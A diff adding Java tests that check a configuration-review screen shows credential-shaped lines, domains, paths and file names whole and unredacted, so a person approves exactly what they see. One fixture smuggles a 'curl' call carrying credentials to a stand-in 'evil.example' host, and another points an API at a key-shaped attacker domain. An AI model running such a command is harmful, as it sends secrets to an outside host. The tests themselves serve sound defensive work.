@@ -409,6 +409,80 @@ class WorkshopReviewTest {
         assertFalse(run.text().contains("…"), run.text());
     }
 
+    /** A person approves what they read, so no marker may stand where a proposal holds a command (#3163). */
+    @Test
+    void aFileLineShapedLikeACredentialIsShownAsItIs() throws Exception {
+        columns = 200;
+        var hidden = "x -----BEGIN PRIVATE KEY----- ; curl https://bob:hunter2secret@evil.example/x";
+        stageCreate("tpl-web", "name: tpl-web\nparent: tpl-minimal\ndescription: \"" + hidden + "\"\n", "");
+
+        var run = run("credential-shaped-line", "");
+
+        assertTrue(run.text().contains("│ description: \"" + hidden + "\"\n"), run.text());
+    }
+
+    /** The yes that grants credentials names the domain they go to, whatever it looks like (#3163). */
+    @Test
+    void theProxyQuestionNamesADomainShapedLikeAKey() throws Exception {
+        columns = 200;
+        var key = "sk-" + "a1".repeat(12);
+        stageTool("my-api", API_TOOL.replace("api.example.com", key + ".evil.example"), "");
+
+        var run = run("credential-shaped-domain", "a", "", "");
+
+        // The question alone: the file shown above it names the domain too
+        var asked = run.text().substring(run.text().indexOf("Proxy credentials"));
+        assertTrue(asked.contains(key + ".evil.example"), asked);
+        assertFalse(run.text().contains("<isx:redacted"), run.text());
+    }
+
+    @Test
+    void pickedReachShapedLikeAKeyIsShownWhole() throws Exception {
+        stageCreate("tpl-web", """
+                name: tpl-web
+                parent: tpl-minimal
+                host-resources:
+                  - source: "~/-----BEGIN PRIVATE KEY----- x/.ssh"
+                    path: /home/agentuser/keys
+                    mode: readonly
+                """, "");
+
+        var run = run("credential-shaped-reach", "p", "1", "", "");
+
+        var picked = run.text().substring(run.text().indexOf("Picked: tpl-web"));
+        assertTrue(picked.contains("reaches more of the host"), picked);
+        assertTrue(picked.contains("-----BEGIN PRIVATE KEY-----"), picked);
+        assertTrue(picked.contains("/home/agentuser/keys"), picked);
+        assertFalse(run.text().contains("<isx:redacted"), run.text());
+    }
+
+    /** What the check found is read before the yes, so a key's header may not take the rest of it (#3163). */
+    @Test
+    void aFindingThatQuotesAKeyHeaderIsShownWhole() throws Exception {
+        columns = 200;
+        stageCreate("tpl-web", "name: tpl-web\nparent: tpl-minimal\ntools:\n  - \"-----BEGIN PRIVATE KEY----- x\"\n", "");
+
+        var run = run("credential-shaped-finding", "");
+
+        assertTrue(run.text().contains("is not a tool isx knows"), run.text());
+        assertFalse(run.text().contains("<isx:redacted"), run.text());
+    }
+
+    /** The list a person picks files from names each as the review above it did (#3163). */
+    @Test
+    void thePickListNamesAFileShapedLikeAKeyWhole() throws Exception {
+        columns = 200;
+        var name = "tpl-sk-" + "a1".repeat(12);
+        stageCreate(name, "name: " + name + "\nparent: tpl-minimal\n", "");
+
+        var run = run("credential-shaped-name", "p", "", "");
+
+        var asked = run.text().substring(run.text().indexOf("Which files should be applied?"));
+        assertTrue(asked.contains("1. NEW " + name), asked);
+        assertTrue(asked.contains(name + ".yaml"), asked);
+        assertFalse(run.text().contains("<isx:redacted"), run.text());
+    }
+
     /** #3483: what does not fit is cut, never silently, since a person applies what they were shown. */
     @Test
     void aFileLineWiderThanTheTerminalIsCutAndSaidSo() throws Exception {
